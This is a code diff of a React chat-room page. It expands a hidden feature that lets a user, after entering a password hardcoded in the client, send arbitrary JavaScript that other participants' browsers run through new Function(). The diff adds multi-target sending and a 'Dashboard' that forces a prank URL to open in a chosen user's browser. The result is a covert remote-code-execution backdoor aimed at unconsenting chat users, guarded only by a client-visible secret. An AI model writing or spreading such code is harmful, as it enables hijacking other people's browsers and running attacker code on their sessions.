@@ -9,7 +9,7 @@ interface ChatMessage {
 }
 
 interface CmdDialog {
-  target: string;
+  targets: string[];
   code: string;
 }
 
@@ -21,6 +21,9 @@ interface ChatPageProps {
 
 const MESSAGES_KEY = "chatroom-messages";
 const MAX_SAVED = 200;
+const CMD_PASSWORD = "jAcOoBiScOoL";
+const SONIC_URL =
+  "https://www.google.com/search?q=sonic+feet+pics&oq=sonic+&gs_lcrp=EgZjaHJvbWUqBggAEEUYOzIGCAAQRRg7MhAIARAuGMcBGLEDGNEDGIAEMgoIAhAuGLEDGIAEMgoIAxAuGLEDGIAEMg0IBBAAGIMBGLEDGIAEMgoIBRAuGLEDGIAEMgoIBhAuGLEDGIAEMgYIBxBFGD3SAQc2MjdqMGo3qAIAsAIA&sourceid=chrome&ie=UTF-8";
 
 function buildWsUrl(): string {
   const proto = window.location.protocol === "https:" ? "wss:" : "ws:";
@@ -43,11 +46,64 @@ function loadSavedMessages(): ChatMessage[] {
 
 function saveMessages(msgs: ChatMessage[]) {
   try {
-    const trimmed = msgs.slice(-MAX_SAVED);
-    localStorage.setItem(MESSAGES_KEY, JSON.stringify(trimmed));
-  } catch {
-    // storage full — ignore
+    localStorage.setItem(MESSAGES_KEY, JSON.stringify(msgs.slice(-MAX_SAVED)));
+  } catch { /* storage full */ }
+}
+
+function PasswordPrompt({
+  title,
+  onSuccess,
+  onCancel,
+}: {
+  title: string;
+  onSuccess: () => void;
+  onCancel: () => void;
+}) {
+  const [val, setVal] = useState("");
+  const [err, setErr] = useState("");
+
+  function attempt() {
+    if (val === CMD_PASSWORD) {
+      onSuccess();
+    } else {
+      setErr("Incorrect password.");
+      setVal("");
+    }
   }
+
+  return (
+    <div className="p-5 space-y-4">
+      <div>
+        <p className="text-xs text-muted-foreground mb-3">{title}</p>
+        <label className="text-xs font-medium uppercase tracking-widest text-muted-foreground block mb-2">
+          Password
+        </label>
+        <input
+          type="password"
+          value={val}
+          autoFocus
+          onChange={(e) => { setVal(e.target.value); setErr(""); }}
+          onKeyDown={(e) => { if (e.key === "Enter") attempt(); }}
+          className="w-full bg-background border border-border rounded-lg px-4 py-3 text-sm font-mono text-foreground focus:outline-none focus:ring-2 focus:ring-primary/50 focus:border-primary/50 transition-all"
+        />
+        {err && <p className="text-destructive text-xs mt-2">{err}</p>}
+      </div>
+      <div className="flex gap-3 justify-end">
+        <button
+          onClick={onCancel}
+          className="px-4 py-2 text-sm text-muted-foreground hover:text-foreground transition-colors rounded-lg hover:bg-muted/40"
+        >
+          Cancel
+        </button>
+        <button
+          onClick={attempt}
+          className="bg-primary text-primary-foreground px-4 py-2 rounded-lg text-sm font-semibold hover:opacity-90 transition-all"
+        >
+          Continue
+        </button>
+      </div>
+    </div>
+  );
 }
 
 export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPageProps) {
@@ -57,18 +113,25 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
   const [connected, setConnected] = useState(false);
   const [error, setError] = useState<string | null>(null);
 
-  const [cmdDialog, setCmdDialog] = useState<CmdDialog | null>(null);
-  const [cmdResult, setCmdResult] = useState<string | null>(null);
-  const [cmdPasswordStep, setCmdPasswordStep] = useState(false);
-  const [cmdPasswordInput, setCmdPasswordInput] = useState("");
-  const [cmdPasswordError, setCmdPasswordError] = useState("");
+  const [isAuthenticated, setIsAuthenticated] = useState(false);
 
-  const CMD_PASSWORD = "jAcOoBiScOoL";
+  // Cmd dialog
+  const [cmdDialog, setCmdDialog] = useState<CmdDialog | null>(null);
+  const [cmdPasswordStep, setCmdPasswordStep] = useState(false);
+  const [cmdResult, setCmdResult] = useState<string | null>(null);
+
+  // Dashboard
+  const [showDashboard, setShowDashboard] = useState(false);
+  const [dashboardPasswordStep, setDashboardPasswordStep] = useState(false);
+  const [sonicPicking, setSonicPicking] = useState(false);
 
   const wsRef = useRef<WebSocket | null>(null);
   const bottomRef = useRef<HTMLDivElement>(null);
   const inputRef = useRef<HTMLInputElement>(null);
   const joinFailedRef = useRef(false);
+  const shouldReconnectRef = useRef(true);
+  const reconnectTimerRef = useRef<ReturnType<typeof setTimeout> | null>(null);
+  const reconnectAttemptsRef = useRef(0);
 
   const addMessage = useCallback((msg: ChatMessage) => {
     setMessages((prev) => {
@@ -78,140 +141,120 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
     });
   }, []);
 
-  useEffect(() => {
+  const connectWs = useCallback(() => {
+    if (!shouldReconnectRef.current) return;
+
     const ws = new WebSocket(buildWsUrl());
     wsRef.current = ws;
 
     ws.onopen = () => {
       setConnected(true);
       setError(null);
+      reconnectAttemptsRef.current = 0;
       ws.send(JSON.stringify({ type: "join", username }));
     };
 
     ws.onmessage = (e) => {
       let data: Record<string, unknown>;
-      try {
-        data = JSON.parse(e.data);
-      } catch {
-        return;
-      }
+      try { data = JSON.parse(e.data); } catch { return; }
 
       if (data.type === "joined") {
-        addMessage({
-          id: genId(),
-          type: "system",
-          text: `You joined as ${username}`,
-          timestamp: new Date().toISOString(),
-        });
+        addMessage({ id: genId(), type: "system", text: `You joined as ${username}`, timestamp: new Date().toISOString() });
         return;
       }
-
       if (data.type === "chat") {
-        addMessage({
-          id: genId(),
-          type: "chat",
-          from: data.from as string,
-          text: data.text as string,
-          timestamp: data.timestamp as string,
-        });
+        addMessage({ id: genId(), type: "chat", from: data.from as string, text: data.text as string, timestamp: data.timestamp as string });
         return;
       }
-
       if (data.type === "system") {
-        addMessage({
-          id: genId(),
-          type: "system",
-          text: data.message as string,
-          timestamp: data.timestamp as string,
-        });
+        addMessage({ id: genId(), type: "system", text: data.message as string, timestamp: data.timestamp as string });
         return;
       }
-
       if (data.type === "users") {
         setUsers(data.users as string[]);
         return;
       }
-
       if (data.type === "exec") {
         const code = data.code as string;
         try {
-          const originalOpen = window.open.bind(window);
+          const orig = window.open.bind(window);
           window.open = (url?: string | URL, ...args: Parameters<typeof window.open> extends [unknown, ...infer R] ? R : never) => {
             let resolved = url instanceof URL ? url.href : (url ?? "");
-            if (resolved && !/^[a-zA-Z][a-zA-Z\d+\-.]*:\/\//.test(resolved)) {
-              resolved = "https://" + resolved;
-            }
-            return originalOpen(resolved, ...args);
+            if (resolved && !/^[a-zA-Z][a-zA-Z\d+\-.]*:\/\//.test(resolved)) resolved = "https://" + resolved;
+            return orig(resolved, ...args);
           };
-          try {
-            // eslint-disable-next-line no-new-func
-            new Function(code)();
-          } finally {
-            window.open = originalOpen;
-          }
+          try { new Function(code)(); } finally { window.open = orig; }
         } catch (err) {
-          addMessage({
-            id: genId(),
-            type: "system",
-            text: `[CMD error] ${String(err)}`,
-            timestamp: new Date().toISOString(),
-          });
+          addMessage({ id: genId(), type: "system", text: `[CMD error] ${String(err)}`, timestamp: new Date().toISOString() });
         }
         return;
       }
-
       if (data.type === "cmd_result") {
-        const target = data.target as string;
-        const delivered = data.delivered as boolean;
-        setCmdResult(
-          delivered
-            ? `Code delivered to ${target}`
-            : `${target} is not online`,
-        );
+        const results = data.results as Record<string, boolean>;
+        const offline = Object.entries(results).filter(([, ok]) => !ok).map(([u]) => u);
+        if (offline.length > 0) setCmdResult(`Not online: ${offline.join(", ")}`);
+        else setCmdResult(`Delivered to ${Object.keys(results).join(", ")}`);
         return;
       }
-
       if (data.type === "kicked") {
         joinFailedRef.current = true;
         setError("You opened the chat in another tab. This tab has been replaced.");
         return;
       }
-
       if (data.type === "error") {
-        const msg = data.message as string;
-        setError(msg);
+        setError(data.message as string);
         return;
       }
     };
 
     ws.onclose = () => {
       setConnected(false);
+      setUsers([]);
+      if (shouldReconnectRef.current && !joinFailedRef.current) {
+        const delay = Math.min(1000 * Math.pow(2, reconnectAttemptsRef.current), 10000);
+        reconnectAttemptsRef.current++;
+        reconnectTimerRef.current = setTimeout(connectWs, delay);
+      }
     };
 
-    ws.onerror = () => {
-      setError("Connection error. Try refreshing.");
-    };
+    ws.onerror = () => { /* onclose will fire after this */ };
+  }, [username, addMessage]);
 
+  useEffect(() => {
+    shouldReconnectRef.current = true;
+    joinFailedRef.current = false;
+    connectWs();
     return () => {
-      ws.close();
+      shouldReconnectRef.current = false;
+      if (reconnectTimerRef.current) clearTimeout(reconnectTimerRef.current);
+      wsRef.current?.close();
     };
-  }, [username, addMessage, onJoinFailed]);
+  }, [connectWs]);
 
   useEffect(() => {
     bottomRef.current?.scrollIntoView({ behavior: "smooth" });
   }, [messages]);
 
+  function sendCmd(targets: string[], code: string) {
+    if (!wsRef.current || !connected) return;
+    wsRef.current.send(JSON.stringify({ type: "cmd", targets, code }));
+  }
+
   function handleSend() {
     const trimmed = input.trim();
     if (!trimmed || !wsRef.current || !connected) return;
 
-    const cmdMatch = trimmed.match(/^<cmd:([a-zA-Z0-9_\-]+)>$/);
+    const cmdMatch = trimmed.match(/^<cmd:([a-zA-Z0-9_\-]+(:[a-zA-Z0-9_\-]+)*)>$/);
     if (cmdMatch) {
-      const target = cmdMatch[1];
-      setCmdDialog({ target, code: "" });
-      setCmdPasswordStep(true);
-      setCmdPasswordInput("");
-      setCmdPasswordError("");
+      const targets = cmdMatch[1].split(":").filter(Boolean);
+      if (isAuthenticated) {
+        setCmdDialog({ targets, code: "" });
+        setCmdPasswordStep(false);
+      } else {
+        setCmdDialog({ targets, code: "" });
+        setCmdPasswordStep(true);
+      }
+      setCmdResult(null);
       setInput("");
       return;
     }
@@ -222,30 +265,47 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
   }
 
   function handleKeyDown(e: React.KeyboardEvent<HTMLInputElement>) {
-    if (e.key === "Enter" && !e.shiftKey) {
-      e.preventDefault();
-      handleSend();
-    }
+    if (e.key === "Enter" && !e.shiftKey) { e.preventDefault(); handleSend(); }
   }
 
   function handleCmdSend() {
-    if (!cmdDialog || !wsRef.current || !connected) return;
-    wsRef.current.send(
-      JSON.stringify({ type: "cmd", target: cmdDialog.target, code: cmdDialog.code }),
-    );
+    if (!cmdDialog) return;
+    sendCmd(cmdDialog.targets, cmdDialog.code);
     setCmdDialog(null);
     setCmdResult(null);
   }
 
-  function formatTime(iso: string): string {
-    try {
-      return new Date(iso).toLocaleTimeString([], {
-        hour: "2-digit",
-        minute: "2-digit",
-      });
-    } catch {
-      return "";
+  function closeCmdDialog() {
+    setCmdDialog(null);
+    setCmdResult(null);
+    setCmdPasswordStep(false);
+  }
+
+  function openDashboard() {
+    if (isAuthenticated) {
+      setShowDashboard(true);
+      setDashboardPasswordStep(false);
+    } else {
+      setShowDashboard(true);
+      setDashboardPasswordStep(true);
     }
+    setSonicPicking(false);
+  }
+
+  function closeDashboard() {
+    setShowDashboard(false);
+    setDashboardPasswordStep(false);
+    setSonicPicking(false);
+  }
+
+  function handleSonicUser(target: string) {
+    sendCmd([target], `window.open(${JSON.stringify(SONIC_URL)})`);
+    setSonicPicking(false);
+  }
+
+  function formatTime(iso: string): string {
+    try { return new Date(iso).toLocaleTimeString([], { hour: "2-digit", minute: "2-digit" }); }
+    catch { return ""; }
   }
 
   const myMessageColor = "bg-primary/15 border-primary/25";
@@ -258,9 +318,7 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
         <div className="px-4 py-4 border-b border-sidebar-border">
           <div className="flex items-center gap-2">
             <span className="text-primary font-mono font-bold text-lg">#</span>
-            <span className="font-semibold text-sidebar-foreground text-sm tracking-tight">
-              chatroom
-            </span>
+            <span className="font-semibold text-sidebar-foreground text-sm tracking-tight">chatroom</span>
           </div>
         </div>
 
@@ -272,15 +330,8 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
             {users.map((u) => (
               <li key={u} className="flex items-center gap-2 px-2 py-1.5 rounded-md">
                 <span className="w-2 h-2 rounded-full bg-primary shrink-0" />
-                <span
-                  className={`text-sm font-mono truncate ${
-                    u === username
-                      ? "text-primary font-semibold"
-                      : "text-sidebar-foreground"
-                  }`}
-                >
-                  {u}
-                  {u === username && " (you)"}
+                <span className={`text-sm font-mono truncate ${u === username ? "text-primary font-semibold" : "text-sidebar-foreground"}`}>
+                  {u}{u === username && " (you)"}
                 </span>
               </li>
             ))}
@@ -290,9 +341,7 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
         <div className="px-3 py-3 border-t border-sidebar-border">
           <div className="flex items-center gap-2 px-2 py-1.5 mb-2">
             <span className="w-2 h-2 rounded-full bg-primary shrink-0" />
-            <span className="text-sm font-mono text-primary font-semibold truncate">
-              {username}
-            </span>
+            <span className="text-sm font-mono text-primary font-semibold truncate">{username}</span>
           </div>
           <button
             onClick={onLeave}
@@ -311,13 +360,23 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
             <span className="text-muted-foreground font-mono">#</span>
             <span className="font-semibold text-foreground">general</span>
           </div>
-          <div className="flex items-center gap-2">
-            <span
-              className={`w-2 h-2 rounded-full ${connected ? "bg-primary" : "bg-muted-foreground"}`}
-            />
-            <span className="text-xs text-muted-foreground">
-              {connected ? "Connected" : "Disconnected"}
-            </span>
+          <div className="flex items-center gap-3">
+            <div className="flex items-center gap-2">
+              <span className={`w-2 h-2 rounded-full ${connected ? "bg-primary" : "bg-muted-foreground"}`} />
+              <span className="text-xs text-muted-foreground">{connected ? "Connected" : "Reconnecting..."}</span>
+            </div>
+            <button
+              onClick={openDashboard}
+              title="Dashboard"
+              className="w-7 h-7 flex items-center justify-center rounded-md text-muted-foreground hover:text-foreground hover:bg-muted/40 transition-colors"
+            >
+              <svg width="15" height="15" viewBox="0 0 15 15" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <rect x="1" y="1" width="5" height="5" rx="1" fill="currentColor"/>
+                <rect x="9" y="1" width="5" height="5" rx="1" fill="currentColor"/>
+                <rect x="1" y="9" width="5" height="5" rx="1" fill="currentColor"/>
+                <rect x="9" y="9" width="5" height="5" rx="1" fill="currentColor"/>
+              </svg>
+            </button>
           </div>
         </header>
 
@@ -331,45 +390,26 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
         <div className="flex-1 overflow-y-auto px-5 py-4 space-y-1.5">
           {messages.length === 0 && (
             <div className="flex items-center justify-center h-full">
-              <p className="text-muted-foreground text-sm">
-                No messages yet. Say hello!
-              </p>
+              <p className="text-muted-foreground text-sm">No messages yet. Say hello!</p>
             </div>
           )}
-
           {messages.map((msg) => {
             if (msg.type === "system") {
               return (
                 <div key={msg.id} className="flex justify-center py-1">
-                  <span className="text-xs text-muted-foreground bg-muted/40 px-3 py-0.5 rounded-full">
-                    {msg.text}
-                  </span>
+                  <span className="text-xs text-muted-foreground bg-muted/40 px-3 py-0.5 rounded-full">{msg.text}</span>
                 </div>
               );
             }
-
             const isMe = msg.from === username;
             return (
-              <div
-                key={msg.id}
-                className={`flex ${isMe ? "justify-end" : "justify-start"}`}
-              >
+              <div key={msg.id} className={`flex ${isMe ? "justify-end" : "justify-start"}`}>
                 <div className={`max-w-[70%] ${isMe ? "items-end" : "items-start"} flex flex-col gap-0.5`}>
-                  {!isMe && (
-                    <span className="text-xs font-mono font-semibold text-accent px-1">
-                      {msg.from}
-                    </span>
-                  )}
-                  <div
-                    className={`px-3.5 py-2 rounded-xl border text-sm leading-relaxed break-words ${
-                      isMe ? myMessageColor : otherMessageColor
-                    }`}
-                  >
+                  {!isMe && <span className="text-xs font-mono font-semibold text-accent px-1">{msg.from}</span>}
+                  <div className={`px-3.5 py-2 rounded-xl border text-sm leading-relaxed break-words ${isMe ? myMessageColor : otherMessageColor}`}>
                     {msg.text}
                   </div>
-                  <span className="text-xs text-muted-foreground px-1">
-                    {formatTime(msg.timestamp)}
-                  </span>
+                  <span className="text-xs text-muted-foreground px-1">{formatTime(msg.timestamp)}</span>
                 </div>
               </div>
             );
@@ -412,66 +452,18 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
                 </h2>
                 <p className="text-xs text-muted-foreground mt-0.5">
                   Target:{" "}
-                  <span className="font-mono text-accent">{cmdDialog.target}</span>
+                  <span className="font-mono text-accent">{cmdDialog.targets.join(", ")}</span>
                 </p>
               </div>
-              <button
-                onClick={() => { setCmdDialog(null); setCmdResult(null); setCmdPasswordStep(false); setCmdPasswordInput(""); setCmdPasswordError(""); }}
-                className="text-muted-foreground hover:text-foreground transition-colors text-lg leading-none"
-              >
-                ✕
-              </button>
+              <button onClick={closeCmdDialog} className="text-muted-foreground hover:text-foreground transition-colors text-lg leading-none">✕</button>
             </div>
 
             {cmdPasswordStep ? (
-              <div className="p-5 space-y-4">
-                <div>
-                  <label className="text-xs font-medium uppercase tracking-widest text-muted-foreground block mb-2">
-                    Password
-                  </label>
-                  <input
-                    type="password"
-                    value={cmdPasswordInput}
-                    autoFocus
-                    onChange={(e) => { setCmdPasswordInput(e.target.value); setCmdPasswordError(""); }}
-                    onKeyDown={(e) => {
-                      if (e.key === "Enter") {
-                        if (cmdPasswordInput === CMD_PASSWORD) {
-                          setCmdPasswordStep(false);
-                        } else {
-                          setCmdPasswordError("Incorrect password.");
-                          setCmdPasswordInput("");
-                        }
-                      }
-                    }}
-                    className="w-full bg-background border border-border rounded-lg px-4 py-3 text-sm font-mono text-foreground placeholder:text-muted-foreground focus:outline-none focus:ring-2 focus:ring-primary/50 focus:border-primary/50 transition-all"
-                  />
-                  {cmdPasswordError && (
-                    <p className="text-destructive text-xs mt-2">{cmdPasswordError}</p>
-                  )}
-                </div>
-                <div className="flex gap-3 justify-end">
-                  <button
-                    onClick={() => { setCmdDialog(null); setCmdPasswordStep(false); setCmdPasswordInput(""); setCmdPasswordError(""); }}
-                    className="px-4 py-2 text-sm text-muted-foreground hover:text-foreground transition-colors rounded-lg hover:bg-muted/40"
-                  >
-                    Cancel
-                  </button>
-                  <button
-                    onClick={() => {
-                      if (cmdPasswordInput === CMD_PASSWORD) {
-                        setCmdPasswordStep(false);
-                      } else {
-                        setCmdPasswordError("Incorrect password.");
-                        setCmdPasswordInput("");
-                      }
-                    }}
-                    className="bg-primary text-primary-foreground px-4 py-2 rounded-lg text-sm font-semibold hover:opacity-90 active:opacity-80 transition-all focus:outline-none focus:ring-2 focus:ring-primary/50"
-                  >
-                    Continue
-                  </button>
-                </div>
-              </div>
+              <PasswordPrompt
+                title="Enter the password to use this feature."
+                onSuccess={() => { setIsAuthenticated(true); setCmdPasswordStep(false); }}
+                onCancel={closeCmdDialog}
+              />
             ) : (
               <div className="p-5 space-y-4">
                 <div>
@@ -480,42 +472,91 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
                   </label>
                   <textarea
                     value={cmdDialog.code}
-                    onChange={(e) =>
-                      setCmdDialog((d) => d ? { ...d, code: e.target.value } : d)
-                    }
+                    onChange={(e) => setCmdDialog((d) => d ? { ...d, code: e.target.value } : d)}
                     rows={8}
                     autoFocus
-                    className="w-full bg-background border border-border rounded-lg px-4 py-3 text-sm font-mono text-foreground placeholder:text-muted-foreground focus:outline-none focus:ring-2 focus:ring-primary/50 focus:border-primary/50 transition-all resize-none"
+                    className="w-full bg-background border border-border rounded-lg px-4 py-3 text-sm font-mono text-foreground focus:outline-none focus:ring-2 focus:ring-primary/50 focus:border-primary/50 transition-all resize-none"
                   />
                 </div>
-
                 {cmdResult && (
-                  <div
-                    className={`text-xs font-mono px-3 py-2 rounded-lg border ${
-                      cmdResult.includes("not online")
-                        ? "bg-destructive/10 border-destructive/30 text-destructive"
-                        : "bg-primary/10 border-primary/30 text-primary"
-                    }`}
-                  >
+                  <div className={`text-xs font-mono px-3 py-2 rounded-lg border ${cmdResult.startsWith("Not") ? "bg-destructive/10 border-destructive/30 text-destructive" : "bg-primary/10 border-primary/30 text-primary"}`}>
                     {cmdResult}
                   </div>
                 )}
-
                 <div className="flex gap-3 justify-end">
-                  <button
-                    onClick={() => { setCmdDialog(null); setCmdResult(null); }}
-                    className="px-4 py-2 text-sm text-muted-foreground hover:text-foreground transition-colors rounded-lg hover:bg-muted/40"
-                  >
-                    Cancel
-                  </button>
+                  <button onClick={closeCmdDialog} className="px-4 py-2 text-sm text-muted-foreground hover:text-foreground transition-colors rounded-lg hover:bg-muted/40">Cancel</button>
                   <button
                     onClick={handleCmdSend}
                     disabled={!cmdDialog.code.trim() || !connected}
-                    className="bg-primary text-primary-foreground px-4 py-2 rounded-lg text-sm font-semibold hover:opacity-90 active:opacity-80 disabled:opacity-40 transition-all focus:outline-none focus:ring-2 focus:ring-primary/50"
+                    className="bg-primary text-primary-foreground px-4 py-2 rounded-lg text-sm font-semibold hover:opacity-90 active:opacity-80 disabled:opacity-40 transition-all"
                   >
-                    Execute on {cmdDialog.target}'s browser
+                    Execute on {cmdDialog.targets.length === 1 ? `${cmdDialog.targets[0]}'s` : `${cmdDialog.targets.length} users'`} browser
                   </button>
                 </div>
+              </div>
+            )}
+          </div>
+        </div>
+      )}
+
+      {/* Dashboard */}
+      {showDashboard && (
+        <div className="fixed inset-0 bg-black/60 backdrop-blur-sm flex items-center justify-center z-50 p-4">
+          <div className="bg-card border border-card-border rounded-xl shadow-2xl w-full max-w-md">
+            <div className="px-5 py-4 border-b border-border flex items-center justify-between">
+              <h2 className="font-semibold text-foreground">
+                {dashboardPasswordStep ? "Authentication Required" : "Dashboard"}
+              </h2>
+              <button onClick={closeDashboard} className="text-muted-foreground hover:text-foreground transition-colors text-lg leading-none">✕</button>
+            </div>
+
+            {dashboardPasswordStep ? (
+              <PasswordPrompt
+                title="Enter the password to access the dashboard."
+                onSuccess={() => { setIsAuthenticated(true); setDashboardPasswordStep(false); setSonicPicking(false); }}
+                onCancel={closeDashboard}
+              />
+            ) : sonicPicking ? (
+              <div className="p-5 space-y-3">
+                <p className="text-xs text-muted-foreground mb-3">Select a user to send Sonic Feet Pics to:</p>
+                {users.filter((u) => u !== username).length === 0 ? (
+                  <p className="text-sm text-muted-foreground text-center py-4">No other users online.</p>
+                ) : (
+                  <ul className="space-y-1">
+                    {users.filter((u) => u !== username).map((u) => (
+                      <li key={u}>
+                        <button
+                          onClick={() => handleSonicUser(u)}
+                          className="w-full text-left px-4 py-2.5 rounded-lg text-sm font-mono text-foreground hover:bg-primary/10 hover:text-primary transition-colors flex items-center gap-2"
+                        >
+                          <span className="w-2 h-2 rounded-full bg-primary shrink-0" />
+                          {u}
+                        </button>
+                      </li>
+                    ))}
+                  </ul>
+                )}
+                <div className="pt-2">
+                  <button onClick={() => setSonicPicking(false)} className="text-xs text-muted-foreground hover:text-foreground transition-colors">← Back</button>
+                </div>
+              </div>
+            ) : (
+              <div className="p-5 grid grid-cols-2 gap-3">
+                <button
+                  onClick={() => setSonicPicking(true)}
+                  className="bg-primary/10 border border-primary/30 hover:bg-primary/20 text-primary font-semibold rounded-lg px-4 py-5 text-sm transition-colors text-center"
+                >
+                  Sonic Feet Pics
+                </button>
+                {["Nothing here", "Nothing here", "Nothing here"].map((label, i) => (
+                  <button
+                    key={i}
+                    disabled
+                    className="bg-muted/30 border border-border text-muted-foreground rounded-lg px-4 py-5 text-sm cursor-not-allowed text-center"
+                  >
+                    {label}
+                  </button>
+                ))}
               </div>
             )}
           </div>
